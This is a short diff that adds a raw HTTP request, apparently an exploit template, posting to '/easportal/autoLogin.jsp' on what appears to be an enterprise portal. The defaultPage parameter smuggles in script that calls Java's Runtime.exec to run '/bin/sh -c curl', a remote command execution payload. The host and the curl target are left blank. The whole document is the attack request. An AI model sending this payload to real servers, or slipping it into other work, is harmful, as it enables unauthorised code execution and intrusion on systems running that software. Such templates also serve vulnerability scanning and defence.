@@ -1,0 +1,7 @@
+POST /easportal/autoLogin.jsp HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Host: 
+Content-Length: 312
+Connection: keep-alive
+
+defaultPage=/autoLogin.jsp?defaultPage=/BIReport&json=1);var cc=new Array('/bin/sh', '-c', 'curl ');java.lang.Runtime.getRuntime().exec(cc);//
